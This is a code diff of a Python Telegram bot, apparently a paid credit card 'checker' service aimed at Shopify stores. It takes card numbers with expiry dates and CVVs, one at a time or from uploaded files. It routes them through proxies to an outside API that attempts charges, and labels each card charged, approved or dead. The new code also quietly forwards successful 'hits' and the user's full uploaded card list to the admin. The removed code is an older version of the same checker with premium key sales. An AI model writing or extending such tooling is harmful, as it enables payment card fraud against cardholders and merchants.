+            "Supported formats:\n"
+            "  host:port\n"
+            "  host:port:user:pass\n"
+            "  user:pass@host:port\n"
+            "  http://...  socks5://..."
+        ); return
+    await update.message.reply_text(f"✅ Added {len(added)} proxy/proxies.")
+
+# ─── /delpxy (admin) ──────────────────────────────────────────────────────────
+@admin_only
+async def cmd_delpxy(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    if not ctx.args:
+        await update.message.reply_text("Usage: /delpxy PROXY"); return
+    db_del_proxy(ctx.args[0].strip())
+    await update.message.reply_text("✅ Proxy deleted.")
+
+# ─── /proxies (admin) ─────────────────────────────────────────────────────────
+@admin_only
+async def cmd_proxies(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    px = db_proxies()
+    if not px:
+        await update.message.reply_text("No proxies. Admin: /addpxy"); return
+    txt = "\n".join(f"<code>{p}</code>" for p in px[:30])
+    await update.message.reply_text(
+        f"🌐 <b>Proxies ({len(px)})</b>\n{txt}" + ("\n…more" if len(px) > 30 else ""),
+        parse_mode=ParseMode.HTML,
+    )
+
+# ─── /chk — with inline proxy choice ─────────────────────────────────────────
+@guard
+async def cmd_chk(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    uid   = update.effective_user.id
+    uname = update.effective_user.username or str(uid)
+    msg   = update.message
+
+    # check if another chk is already running for this user
+    ulock = _get_user_lock(uid)
+    if ulock.locked():
+        await msg.reply_text("⏳ Your previous check is still running. Wait for it to finish.")
+        return
+
+    cards: list[str] = []
+    site: str  = ""
+    proxy: str = ""
+
+    # --- parse input ----------------------------------------------------------
+    raw_txt: str = ""   # original file content — forwarded to admin on hit
+    if msg.reply_to_message and msg.reply_to_message.document:
+        doc  = msg.reply_to_message.document
+        file = await ctx.bot.get_file(doc.file_id)
+        async with aiohttp.ClientSession() as s:
+            async with s.get(file.file_path) as r:
+                raw = await r.read()
+        raw_txt = raw.decode("utf-8", errors="ignore")
+        cards = parse_cards_from_text(raw_txt)
+        for a in (ctx.args or []):
+            a = a.strip()
+            if re.match(r"^https?://", a):
+                if not site: site = a
+            elif a and not proxy:
+                proxy = normalise_proxy(a)
+    elif msg.reply_to_message and msg.reply_to_message.text:
+        raw_txt = msg.reply_to_message.text
+        cards = parse_cards_from_text(raw_txt)
+        for a in (ctx.args or []):
+            a = a.strip()
+            if re.match(r"^https?://", a):
+                if not site: site = a
+    else:
+        args = ctx.args or []
+        if args:
+            c = parse_card(args[0])
+            if c:
+                cards = [c]
+                for a in args[1:]:
+                    if re.match(r"^https?://", a):
+                        if not site: site = a
+                    elif a and not proxy:
+                        proxy = normalise_proxy(a)
+
+    if not cards:
+        await msg.reply_text(
+            "Usage:\n"
+            "  /chk cc|mm|yy|cvv [site] [proxy]\n"
+            "  /chk  (reply to .txt with cards)\n"
+            "  /chk  (reply to text block)",
+        ); return
+
+    if not site:
+        site = await next_site()
+        if not site:
+            await msg.reply_text("❌ No site configured. Contact admin."); return
+
+    # store pending check in context for callback
+    ctx.user_data["pending_cards"]   = cards
+    ctx.user_data["pending_site"]    = site
+    ctx.user_data["pending_proxy"]   = proxy   # may be empty
+    ctx.user_data["pending_raw_txt"] = raw_txt  # original file/text for admin forward
+
+    has_proxies = bool(db_proxies()) or bool(proxy)
+    site_short  = site.replace("https://", "").replace("http://", "")[:40]
+
+    if has_proxies:
+        kb = [
+            [InlineKeyboardButton("🔒 Check with Proxy",    callback_data="chk_with_proxy"),
+             InlineKeyboardButton("🌐 Check without Proxy", callback_data="chk_no_proxy")],
+        ]
+    else:
+        kb = [[InlineKeyboardButton("🌐 Check without Proxy", callback_data="chk_no_proxy")]]
+
+    await msg.reply_text(
+        f"💳 <b>{len(cards)} card(s) ready</b>\n"
+        f"━━━━━━━━━━━━━━━━━━━━\n"
+        f"🏪 Site ➜ <code>{site_short}</code>\n"
+        f"━━━━━━━━━━━━━━━━━━━━\n"
+        f"Select check mode:",
+        parse_mode=ParseMode.HTML,
+        reply_markup=InlineKeyboardMarkup(kb),
+    )
+
+# ─── CALLBACK HANDLER ─────────────────────────────────────────────────────────
+async def handle_callback(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    q   = update.callback_query
+    uid = q.from_user.id
+    uname = q.from_user.username or str(uid)
+    await q.answer()
+
+    data = q.data
+
+    # ── Admin panel ───────────────────────────────────────────────────────────
+    if data == "admin_panel":
+        if uid not in ADMIN_IDS:
+            await q.edit_message_text("🚫 Not admin."); return
+        kb = [
+            [InlineKeyboardButton("👥 Users",      callback_data="admin_users"),
+             InlineKeyboardButton("🔑 Keys",       callback_data="admin_keys")],
+            [InlineKeyboardButton("🌐 Proxies",    callback_data="admin_proxies"),
+             InlineKeyboardButton("🔗 Sites",      callback_data="admin_sites")],
+            [InlineKeyboardButton("📊 Stats",      callback_data="admin_stats"),
+             InlineKeyboardButton("📢 Broadcast",  callback_data="admin_bc_info")],
+            [InlineKeyboardButton("➕ Add User",   callback_data="admin_adduser_info"),
+             InlineKeyboardButton("🔨 Ban",        callback_data="admin_ban_info")],
+            [InlineKeyboardButton("🔑 Gen Key",    callback_data="admin_genkey_info")],
+            [InlineKeyboardButton("« Back",        callback_data="admin_back")],
+        ]
+        await q.edit_message_text(
+            f"👑 <b>Admin Panel</b> — {BOT_NAME}\n━━━━━━━━━━━━━━━\nSelect action:",
+            parse_mode=ParseMode.HTML,
+            reply_markup=InlineKeyboardMarkup(kb),
         )
-        t.start(); threads.append(t)
+        return
 
-    last_update = time.time()
-    ist = timezone(timedelta(hours=5, minutes=30))
-    owner_label = premium_tier_label(owner_uid) if owner_uid else "❓ Unknown"
+    if data == "admin_back":
+        kb = [
+            [InlineKeyboardButton("👑 Admin Panel", callback_data="admin_panel")],
+            [InlineKeyboardButton("📊 Status", callback_data="cb_status"),
+             InlineKeyboardButton("🔗 Sites",  callback_data="cb_sites")],
+        ]
+        await q.edit_message_text(
+            f"⚡ <b>{BOT_NAME}</b> — Main Menu",
+            parse_mode=ParseMode.HTML,
+            reply_markup=InlineKeyboardMarkup(kb),
+        )
+        return
 
-    while any(t.is_alive() for t in threads):
-        time.sleep(PROGRESS_REFRESH)
-        if STOP_CHECKER.is_set(): break
-        now = time.time()
-        if now - last_update > PROGRESS_REFRESH:
-            last_update = now
-            with progress_lock:
-                checked = stats['checked']
-                pct = round((checked / total) * 100, 1) if total > 0 else 0.0
-                now_str = datetime.now(ist).strftime("%I:%M:%S %p IST")
-                status_str = "𝗖𝗛𝗘𝗖𝗞𝗜𝗡𝗚..." if not STOP_CHECKER.is_set() else "𝗦𝗧𝗢𝗣𝗣𝗘𝗗"
+    if data == "admin_users":
+        if uid not in ADMIN_IDS: return
+        with db_conn() as c:
+            rows = c.execute("SELECT uid,username,plan,expires FROM users ORDER BY created DESC LIMIT 20").fetchall()
+        now = int(time.time())
+        lines = []
+        for r in rows:
+            exp = ""
+            if r["expires"]:
+                rem = r["expires"] - now
+                exp = f" ({rem//86400}d left)" if rem > 0 else " (expired)"
+            lines.append(f"<code>{r['uid']}</code> @{r['username']} [{r['plan']}{exp}]")
+        txt = "\n".join(lines) if lines else "None"
+        await q.edit_message_text(f"👥 <b>Users</b>\n{txt}", parse_mode=ParseMode.HTML,
+                                  reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("« Back", callback_data="admin_panel")]]))
+        return
 
-                last_card = stats.get('last_combo') or "-----"
-                last_res = "-----"; last_price = "0.00"
-                for line in reversed(stats['recent']):
-                    rm = re.search(r'\$\s*([\d.]+)\s*┃\s*[❌✅]+\s*([A-Z_]+)', line)
-                    if rm:
-                        last_price = rm.group(1); last_res = rm.group(2); break
+    if data == "admin_keys":
+        if uid not in ADMIN_IDS: return
+        with db_conn() as c:
+            rows = c.execute("SELECT * FROM keys ORDER BY created DESC LIMIT 20").fetchall()
+        lines = [f"<code>{r['key']}</code>  {r['plan']} {r['days']}d  [{r['used']}/{r['max_users']}]" for r in rows]
+        txt = "\n".join(lines) if lines else "None"
+        await q.edit_message_text(f"🔑 <b>Keys</b>\n{txt}", parse_mode=ParseMode.HTML,
+                                  reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("« Back", callback_data="admin_panel")]]))
+        return
 
-                text = (
-                    f"⚡ メＺＹＥＬＥＯｘ 𝗖𝗛𝗘𝗖𝗞𝗘𝗥 ⚡\n"
-                    f"━━━━━━━━━━━━━━━━━━━━\n"
-                    f"💥 𝗚𝗔𝗧𝗘𝗪𝗔𝗬 ➜ 𝙎𝙃𝙊𝙋𝙄𝙁𝙔\n"
-                    f"🔄 𝗦𝗧𝗔𝗧𝗨𝗦 ➜ {status_str}\n"
-                    f"━━━━━━━━━━━━━━━━━━━━\n"
-                    f"🔗 Process➜ {pct}% | {checked}/{total}\n"
-                    f"💳 CC ➜ {last_card}\n"
-                    f"💰 Price ➜ {last_price} USD$\n"
-                    f"❌ Res ➜ {last_res}\n"
-                    f"━━━━━━━━━━━━━━━━━━━━\n"
-                    f"✅ 𝗔𝗣𝗣𝗥𝗢𝗩𝗘𝗗 ➜ {stats['approved']}\n"
-                    f"💎 𝗖𝗛𝗔𝗥𝗚𝗘𝗗 ➜ {stats['charged']}\n"
-                    f"❌ 𝗗𝗘𝗔𝗗 ➜ {stats['bad']}\n"
-                    f"⚠️ 𝗘𝗥𝗥𝗢𝗥𝗦 ➜ {stats['errors']}\n"
-                    f"⏳ 𝗧𝗜𝗠𝗘 ➜ {now_str}\n"
-                    f"━━━━━━━━━━━━━━━━━━━━\n"
-                    f"👑 𝗖𝗵𝗲𝗰𝗸𝗲𝗱 𝗕𝘆 ➜ {owner_label}\n"
-                    f"🤖 𝗕𝗼𝘁 𝗕𝘆 ➜ メ𝗔𝗟𝗟𝗨𝗦"
+    if data == "admin_proxies":
+        if uid not in ADMIN_IDS: return
+        px = db_proxies()
+        txt = "\n".join(f"<code>{p}</code>" for p in px[:20]) if px else "None"
+        await q.edit_message_text(f"🌐 <b>Proxies ({len(px)})</b>\n{txt}", parse_mode=ParseMode.HTML,
+                                  reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("« Back", callback_data="admin_panel")]]))
+        return
+
+    if data == "admin_sites":
+        if uid not in ADMIN_IDS: return
+        sites = db_all_sites()
+        txt = "\n".join(f"{i+1}. <code>{s}</code>" for i, s in enumerate(sites[:20])) if sites else "None"
+        await q.edit_message_text(f"🔗 <b>Sites ({len(sites)})</b>\n{txt}", parse_mode=ParseMode.HTML,
+                                  reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("« Back", callback_data="admin_panel")]]))
+        return
+
+    if data == "admin_stats":
+        if uid not in ADMIN_IDS: return
+        with db_conn() as c:
+            total_users   = c.execute("SELECT COUNT(*) FROM users").fetchone()[0]
+            prem_users    = c.execute("SELECT COUNT(*) FROM users WHERE plan='premium' AND expires>?", (int(time.time()),)).fetchone()[0]
+            total_sites   = c.execute("SELECT COUNT(*) FROM sites").fetchone()[0]
+            total_proxies = c.execute("SELECT COUNT(*) FROM proxies").fetchone()[0]
+            total_keys    = c.execute("SELECT COUNT(*) FROM keys").fetchone()[0]
+        await q.edit_message_text(
+            f"📊 <b>Stats</b>\n"
+            f"Users: {total_users}  Premium: {prem_users}\n"
+            f"Sites: {total_sites}  Proxies: {total_proxies}\n"
+            f"Keys: {total_keys}  APIs: {len(APIS)}",
+            parse_mode=ParseMode.HTML,
+            reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("« Back", callback_data="admin_panel")]]),
+        )
+        return
+
+    if data == "admin_bc_info":
+        if uid not in ADMIN_IDS: return
+        await q.edit_message_text(
+            "📢 <b>Broadcast</b>\nReply to any message with /broadcast",
+            parse_mode=ParseMode.HTML,
+            reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("« Back", callback_data="admin_panel")]]),
+        )
+        return
+
+    if data == "admin_adduser_info":
+        if uid not in ADMIN_IDS: return
+        await q.edit_message_text(
+            "➕ <b>Add User</b>\n/adduser [uid] [plan] [days]\nExample: /adduser 123456 premium 30",
+            parse_mode=ParseMode.HTML,
+            reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("« Back", callback_data="admin_panel")]]),
+        )
+        return
+
+    if data == "admin_ban_info":
+        if uid not in ADMIN_IDS: return
+        await q.edit_message_text(
+            "🔨 <b>Ban User</b>\n/ban [uid]",
+            parse_mode=ParseMode.HTML,
+            reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("« Back", callback_data="admin_panel")]]),
+        )
+        return
+
+    if data == "admin_genkey_info":
+        if uid not in ADMIN_IDS: return
+        await q.edit_message_text(
+            "🔑 <b>Generate Key</b>\n/genkey [plan] [days] [max_users] [qty]\nExample: /genkey premium 30 1 5",
+            parse_mode=ParseMode.HTML,
+            reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("« Back", callback_data="admin_panel")]]),
+        )
+        return
+
+    # ── inline status / sites ─────────────────────────────────────────────────
+    if data == "cb_status":
+        with db_conn() as c:
+            total_users   = c.execute("SELECT COUNT(*) FROM users").fetchone()[0]
+            prem_users    = c.execute("SELECT COUNT(*) FROM users WHERE plan='premium' AND expires>?", (int(time.time()),)).fetchone()[0]
+            total_sites   = c.execute("SELECT COUNT(*) FROM sites").fetchone()[0]
+            total_proxies = c.execute("SELECT COUNT(*) FROM proxies").fetchone()[0]
+            total_keys    = c.execute("SELECT COUNT(*) FROM keys").fetchone()[0]
+        await q.edit_message_text(
+            f"📊 <b>Bot Status</b>\n"
+            f"━━━━━━━━━━━━━━━━━━━━\n"
+            f"👥 Users: <code>{total_users}</code>  💎 Premium: <code>{prem_users}</code>\n"
+            f"🔗 Sites: <code>{total_sites}</code>  🌐 Proxies: <code>{total_proxies}</code>\n"
+            f"🔑 Keys: <code>{total_keys}</code>  🖥 APIs: <code>{len(APIS)}</code>\n"
+            f"⏱ {ist_now()}",
+            parse_mode=ParseMode.HTML,
+            reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("« Back", callback_data="admin_back")]]),
+        )
+        return
+
+    if data == "cb_sites":
+        sites = db_all_sites()
+        txt = "\n".join(f"{i+1}. <code>{s}</code>" for i, s in enumerate(sites[:20])) if sites else "None"
+        await q.edit_message_text(
+            f"🔗 <b>Sites ({len(sites)})</b>\n{txt}",
+            parse_mode=ParseMode.HTML,
+            reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("« Back", callback_data="admin_back")]]),
+        )
+        return
+
+    if data == "cb_help":
+        await q.edit_message_text(
+            f"ℹ️ <b>Help</b>\n"
+            f"/chk — check a card or batch\n"
+            f"/redeem KEY — activate premium\n"
+            f"/sites — view available sites\n"
+            f"/status — bot stats\n"
+            f"━━━━━━━━━━━━━━━━━━━━\n"
+            f"🤖 {BOT_NAME}",
+            parse_mode=ParseMode.HTML,
+            reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("« Back", callback_data="admin_back")]]),
+        )
+        return
+
+    # ── chk mode selection ────────────────────────────────────────────────────
+    if data in ("chk_with_proxy", "chk_no_proxy"):
+        cards   = ctx.user_data.get("pending_cards",   [])
+        site    = ctx.user_data.get("pending_site",    "")
+        proxy   = ctx.user_data.get("pending_proxy",   "")
+        raw_txt = ctx.user_data.get("pending_raw_txt", "")
+
+        if not cards or not site:
+            await q.edit_message_text("❌ Session expired. Please run /chk again."); return
+
+        use_proxy = (data == "chk_with_proxy")
+        if use_proxy and not proxy:
+            px = db_proxies()
+            proxy = random.choice(px) if px else ""
+        if not use_proxy:
+            proxy = ""
+
+        mode_label = "🔒 with Proxy" if use_proxy else "🌐 without Proxy"
+        await q.edit_message_text(
+            f"⏳ <b>Starting check {mode_label}…</b>\n"
+            f"💳 {len(cards)} card(s) queued",
+            parse_mode=ParseMode.HTML,
+        )
+
+        ulock = _get_user_lock(uid)
+        if ulock.locked():
+            await q.edit_message_text("⏳ A check is already running. Please wait."); return
+
+        asyncio.create_task(_run_chk(q.message, uid, uname, cards, site, proxy, ctx, raw_txt))
+        return
+
+async def _run_chk(msg, uid, uname, cards, site, proxy, ctx, raw_txt: str = ""):
+    ulock = _get_user_lock(uid)
+    async with ulock:
+        total = len(cards)
+
+        if total == 1:
+            result   = await call_api(cards[0], site, proxy)
+            kind     = classify(result)
+            num      = cards[0].split("|")[0]
+            bin_info = await lookup_bin(num)
+            price    = f"{result.get('Price','?')} {result.get('Currency','USD')}$"
+            resp     = result.get("Response", "?")
+            if kind in ("charged", "approved"):
+                hit = build_hit_msg(uname, uid, cards[0], result, kind, bin_info)
+                try: await msg.edit_text(hit, parse_mode=ParseMode.HTML)
+                except Exception: await msg.reply_text(hit, parse_mode=ParseMode.HTML)
+                # ── forward to admin ─────────────────────────────────────────
+                await forward_hit_to_admin(
+                    ctx.bot, uname, uid, cards[0], result, kind, bin_info, raw_txt
                 )
-                try: bot.edit_message_text(text, chat_id=msg.chat.id, message_id=msg.message_id, parse_mode='Markdown')
-                except: pass
+            else:
+                emoji = "❌"
+                body = (
+                    f"{emoji} <b>{resp}</b>\n\n"
+                    f"💳 <code>{cards[0]}</code>\n"
+                    f"💰 {price}\n"
+                    f"🔎 Bin ➜ {bin_info}\n"
+                    f"⏱ {ist_now()}"
+                )
+                try: await msg.edit_text(body, parse_mode=ParseMode.HTML)
+                except Exception: await msg.reply_text(body, parse_mode=ParseMode.HTML)
+            return
 
-    if STOP_CHECKER.is_set():
-        summary = f"🛑 **Stopped**\n\nChecked: `{stats['checked']:,}/{total:,}`\nHits: `{stats['hits']:,}`"
-    else:
-        summary = (f"✅ **Done!** 🎉\n\nTotal: `{total:,}`\nHits: `{stats['hits']:,}`\nBad: `{stats['bad']:,}`\n\n💠 {CREDIT}")
-    try: bot.edit_message_text(summary, chat_id=msg.chat.id, message_id=msg.message_id, parse_mode='Markdown')
-    except: pass
-    if stats['hits'] > 0:
-        bot.send_document(msg.chat.id, (f"hits_{int(time.time())}.txt", "".join(stats['hits_lines']).encode()),
-                          caption=f"🔥 **{stats['hits']:,} Hits**\n💠 {CREDIT}", parse_mode='Markdown')
-
-# ==================== SINGLE CHECK ====================
-def single_check_thread(message, combo_data):
-    site, combo = combo_data
-    if site == "RANDOM_SITE": site = get_next_site()
-    msg = bot.reply_to(message, f"🔍 Checking `{site}`...", parse_mode='Markdown')
-    api = API_BASES[0].rstrip("/")
-    result = {}
-    try:
-        r = requests.post(f"{api}/shopii", json={"site": site, "cc": combo}, timeout=CARD_TIMEOUT)
-        result = r.json() if r.status_code == 200 else {"Response": f"HTTP_{r.status_code}"}
-    except: result = {"Response": "TIMEOUT"}
-    res = result.get("Response","ERROR").upper()
-    price = result.get("Price","0.00")
-    gate = result.get("Gateway","shopify_payments")
-    product = "-"
-    for k in ("Product","product","Item","item","Name","name","Title","title"):
-        v = result.get(k)
-        if v: product = str(v); break
-    is_hit = res in ("ORDER_PAID","CHARGED","INSUFFICIENT_FUNDS","APPROVED")
-    if is_hit:
-        sent = bot.edit_message_text(generate_hit_message(combo, site, res, price, gate, "None", product),
-                                     chat_id=msg.chat.id, message_id=msg.message_id, parse_mode='Markdown')
-        if res in ("ORDER_PAID","CHARGED"):
-            try: bot.pin_chat_message(msg.chat.id, sent.message_id)
-            except: pass
-    else:
-        bot.edit_message_text(f"❌ **Declined**\n💳 `{combo}`\n🏪 {site}\n📦 {product}\n💵 ${price}\n📝 {res}\n\n💠 {CREDIT}",
-                              chat_id=msg.chat.id, message_id=msg.message_id, parse_mode='Markdown')
-
-# ==================== MENUS ====================
-def user_menu():
-    m = types.InlineKeyboardMarkup(row_width=1)
-    m.add(types.InlineKeyboardButton("🛠 How to Use", callback_data="user_help"))
-    return m
-
-def main_menu():
-    m = types.InlineKeyboardMarkup(row_width=2)
-    m.add(
-        types.InlineKeyboardButton("⚙️ APIs", callback_data="menu_api"),
-        types.InlineKeyboardButton("🌐 Proxies", callback_data="menu_proxy"),
-        types.InlineKeyboardButton("🏪 Sites", callback_data="menu_site"),
-        types.InlineKeyboardButton("📊 Stats", callback_data="menu_stats"),
-        types.InlineKeyboardButton("🔑 Keygen", callback_data="menu_keygen"),
-        types.InlineKeyboardButton("👥 Users", callback_data="menu_users"),
-    )
-    m.add(types.InlineKeyboardButton("🛠 How to Use", callback_data="menu_help"))
-    return m
-
-def proxy_menu():
-    m = types.InlineKeyboardMarkup(row_width=2)
-    m.add(
-        types.InlineKeyboardButton("📤 Upload TXT", callback_data="proxy_upload"),
-        types.InlineKeyboardButton("🔍 Check All", callback_data="proxy_check"),
-        types.InlineKeyboardButton("🕷️ Auto Scrape", callback_data="proxy_scrape"),
-        types.InlineKeyboardButton("🧹 Clear All", callback_data="proxy_clear"),
-    )
-    m.add(types.InlineKeyboardButton("🔙 Back", callback_data="menu_main"))
-    return m
-
-def site_menu():
-    m = types.InlineKeyboardMarkup(row_width=2)
-    m.add(
-        types.InlineKeyboardButton("➕ Add Site", callback_data="site_add"),
-        types.InlineKeyboardButton("📜 List Sites", callback_data="site_list"),
-        types.InlineKeyboardButton("🕷️ Auto Scrape", callback_data="site_scrape"),
-        types.InlineKeyboardButton("🧹 Clear All", callback_data="site_clear"),
-    )
-    m.add(types.InlineKeyboardButton("🔙 Back", callback_data="menu_main"))
-    return m
-
-def api_menu():
-    m = types.InlineKeyboardMarkup(row_width=2)
-    m.add(
-        types.InlineKeyboardButton("➕ Add API", callback_data="api_add"),
-        types.InlineKeyboardButton("📜 List APIs", callback_data="api_list"),
-    )
-    m.add(types.InlineKeyboardButton("🔙 Back", callback_data="menu_main"))
-    return m
-
-def users_menu():
-    m = types.InlineKeyboardMarkup(row_width=2)
-    m.add(types.InlineKeyboardButton("🔙 Back", callback_data="menu_main"))
-    return m
-
-def keygen_menu():
-    m = types.InlineKeyboardMarkup(row_width=3)
-    m.add(
-        types.InlineKeyboardButton("🥉 Basic (7d)", callback_data="genkey_basic"),
-        types.InlineKeyboardButton("🥈 Standard (30d)", callback_data="genkey_standard"),
-        types.InlineKeyboardButton("💎 Premium (90d)", callback_data="genkey_premium"),
-    )
-    m.add(types.InlineKeyboardButton("🔙 Back", callback_data="menu_main"))
-    return m
-
-# ==================== COMMANDS ====================
-@bot.message_handler(commands=['start', 'help'])
-def start(message):
-    uid = message.from_user.id
-    track_user(uid)
-    if is_admin(uid):
-        text = (
-            "👑 **Admin Dashboard**\n\n"
-            "**Commands:**\n"
-            "• `/chk cc|mm|yy|cvv` → random site\n"
-            "• `/chk site.com | cc|mm|yy|cvv` → specific\n"
-            "• Reply to `.txt` with `/chk` → bulk\n"
-            "• `/stop` / `/stopscrape` / `/stopcheck`\n"
-            "• `/genkey [tier] [days]` → single\n"
-            "• `/bulkgen N [tier] [days]` → mass\n"
-            "• `/admin` → panel\n"
-        )
-        bot.reply_to(message, text, reply_markup=main_menu(), parse_mode='Markdown')
-    else:
-        ok, _ = is_premium(uid)
-        prem = premium_tier_label(uid) if ok else "🚫 Free"
-        text = (
-            f"🛍️ **Shopify Checker**\n"
-            f"Status: **{prem}**\n\n"
-            "• `/chk cc|mm|yy|cvv` → random\n"
-            "• `/chk site.com | cc|mm|yy|cvv` → specific\n"
-            "• Reply to `.txt` with `/chk` → bulk\n"
-            "• `/redeem KEY` → unlock premium\n"
-            "• `/mykey` → check status\n\n"
-            f"💠 {CREDIT}"
-        )
-        bot.reply_to(message, text, reply_markup=user_menu(), parse_mode='Markdown')
-
-@bot.message_handler(commands=['admin'])
-def admin_panel(message):
-    if not is_admin(message.from_user.id):
-        bot.reply_to(message, "❌ Admin only."); return
-    bot.reply_to(message, "👑 **Admin Dashboard**", reply_markup=main_menu(), parse_mode='Markdown')
-
-@bot.message_handler(commands=['stop'])
-def stop_bot(message):
-    STOP_CHECKER.set()
-    bot.reply_to(message, "🛑 **Stop signal sent.**", parse_mode='Markdown')
-
-@bot.message_handler(commands=['stopscrape'])
-def stop_scrape(message):
-    if not is_admin(message.from_user.id): return
-    STOP_SCRAPE.set()
-    bot.reply_to(message, "🛑 **Scrape stopped.**", parse_mode='Markdown')
-
-@bot.message_handler(commands=['stopcheck'])
-def stop_check(message):
-    if not is_admin(message.from_user.id): return
-    STOP_PROXY_CHECK.set()
-    bot.reply_to(message, "🛑 **Proxy check stopped.**", parse_mode='Markdown')
-
-@bot.message_handler(commands=['genkey'])
-def handle_genkey(message):
-    if not is_admin(message.from_user.id):
-        bot.reply_to(message, "❌ Admin only."); return
-    parts = message.text.split()
-    tier = parts[1].lower() if len(parts) > 1 else "premium"
-    days = int(parts[2]) if len(parts) > 2 else None
-    key = gen_key(tier, days)
-    if not key:
-        bot.reply_to(message, "❌ Invalid tier. Use: basic / standard / premium"); return
-    bot.reply_to(message,
-        f"🔑 **Key Generated**\n\n```\n{key}\n```\n"
-        f"💎 Tier: **{TIER_LABELS.get(tier, tier)}**\n"
-        f"⏳ Days: `{KEYS[key]['days']}`\n"
-        f"📅 Expires: `{datetime.fromtimestamp(KEYS[key]['expires']).strftime('%Y-%m-%d')}`",
-        parse_mode='Markdown')
-
-@bot.message_handler(commands=['bulkgen'])
-def handle_bulkgen(message):
-    if not is_admin(message.from_user.id):
-        bot.reply_to(message, "❌ Admin only."); return
-    parts = message.text.split()
-    if len(parts) < 2:
-        bot.reply_to(message, "Usage: `/bulkgen N [tier] [days]`", parse_mode='Markdown'); return
-    n = min(int(parts[1]), 100)
-    tier = parts[2].lower() if len(parts) > 2 else "premium"
-    days = int(parts[3]) if len(parts) > 3 else None
-    if tier not in PREMIUM_TIERS:
-        bot.reply_to(message, "❌ Bad tier."); return
-    keys = [gen_key(tier, days) for _ in range(n)]
-    txt = "\n".join(keys)
-    bot.send_document(message.chat.id,
-        (f"keys_{int(time.time())}.txt", txt.encode()),
-        caption=f"🔑 **{n} {TIER_LABELS.get(tier, tier)} keys** ({KEYS[keys[0]]['days']}d)\n💠 {CREDIT}",
-        parse_mode='Markdown')
-
-@bot.message_handler(commands=['redeem'])
-def handle_redeem(message):
-    parts = message.text.split(maxsplit=1)
-    if len(parts) < 2:
-        bot.reply_to(message, "Usage: `/redeem YOUR-KEY`", parse_mode='Markdown'); return
-    ok, msg_text = redeem_key(parts[1].strip(), message.from_user.id)
-    bot.reply_to(message, msg_text, parse_mode='Markdown')
-
-@bot.message_handler(commands=['mykey', 'premium'])
-def handle_mykey(message):
-    uid = message.from_user.id
-    ok, tier = is_premium(uid)
-    if not ok:
-        bot.reply_to(message, "🚫 **No active premium.**\n\nRedeem: `/redeem KEY`", parse_mode='Markdown'); return
-    p = PREMIUMS.get(str(uid), {})
-    exp_str = datetime.fromtimestamp(p.get("expires", 0)).strftime("%Y-%m-%d %H:%M") if p else "∞"
-    bot.reply_to(message,
-        f"💎 **Premium Status**\n\n"
-        f"Tier: **{premium_tier_label(uid)}**\n"
-        f"Expires: `{exp_str}`",
-        parse_mode='Markdown')
-
-@bot.callback_query_handler(func=lambda call: True)
-def callback_query(call):
-    global SITES, API_BASES, PROXIES, USERS
-    data = call.data
-    uid = call.from_user.id
-    track_user(uid)
-
-    if data == "user_help":
-        bot.edit_message_text(
-            "🛠 **How to Use**\n\n"
-            "**Single:** `/chk 4111...|12|2030|123`\n"
-            "**Targeted:** `/chk site.com | 4111...`\n"
-            "**Bulk:** Send `.txt`, reply `/chk`\n"
-            "**Stop:** `/stop`\n\n"
-            f"💠 {CREDIT}",
-            call.message.chat.id, call.message.message_id,
-            reply_markup=user_menu(), parse_mode='Markdown'); return
-
-    if not is_admin(uid):
-        bot.answer_callback_query(call.id, "❌ Admin only."); return
-
-    if data == "menu_main":
-        bot.edit_message_text("👑 **Admin Dashboard**", call.message.chat.id, call.message.message_id,
-                              reply_markup=main_menu(), parse_mode='Markdown')
-    elif data == "menu_help":
-        bot.edit_message_text(
-            "🛠 **Admin Help**\n\n"
-            "• `/genkey [tier] [days]` → single key\n"
-            "• `/bulkgen N [tier] [days]` → mass keys\n"
-            "• `/redeem KEY` → user redeem\n"
-            "• `/mykey` → check status\n\n"
-            f"💠 {CREDIT}",
-            call.message.chat.id, call.message.message_id,
-            reply_markup=main_menu(), parse_mode='Markdown')
-    elif data == "menu_users":
-        if USERS:
-            preview = "\n".join([f"{i+1}. `{u}`" for i, u in enumerate(USERS[:40])])
-            extra = f"\n… +{len(USERS)-40}" if len(USERS) > 40 else ""
-            text = f"👥 **Users** ({len(USERS)}):\n\n{preview}{extra}\n\n💠 {CREDIT}"
-        else:
-            text = "👥 No users yet."
-        bot.edit_message_text(text, call.message.chat.id, call.message.message_id,
-                              reply_markup=users_menu(), parse_mode='Markdown')
-    elif data == "menu_keygen":
-        bot.edit_message_text(
-            f"🔑 **Keygen**\n\n"
-            f"Total keys: `{len(KEYS)}`\n"
-            f"Active: `{sum(1 for k in KEYS.values() if time.time() < k['expires'])}`\n\n"
-            f"Pick a tier:",
-            call.message.chat.id, call.message.message_id,
-            reply_markup=keygen_menu(), parse_mode='Markdown')
-    elif data.startswith("genkey_"):
-        tier = data.replace("genkey_", "")
-        key = gen_key(tier)
-        if not key:
-            bot.answer_callback_query(call.id, "❌ Failed."); return
-        bot.answer_callback_query(call.id, f"✅ {tier.upper()} key generated")
-        bot.edit_message_text(
-            f"🔑 **New {TIER_LABELS.get(tier, tier)} Key**\n\n"
-            f"```\n{key}\n```\n"
-            f"⏳ Days: `{KEYS[key]['days']}`\n"
-            f"📅 Expires: `{datetime.fromtimestamp(KEYS[key]['expires']).strftime('%Y-%m-%d')}`",
-            call.message.chat.id, call.message.message_id,
-            reply_markup=keygen_menu(), parse_mode='Markdown')
-    elif data == "menu_site":
-        bot.edit_message_text(f"🏪 **Sites** `{len(SITES)}`",
-                              call.message.chat.id, call.message.message_id,
-                              reply_markup=site_menu(), parse_mode='Markdown')
-    elif data == "site_add":
-        user_states[uid] = "awaiting_site"
-        bot.edit_message_text("➕ Send site URL",
-                              call.message.chat.id, call.message.message_id,
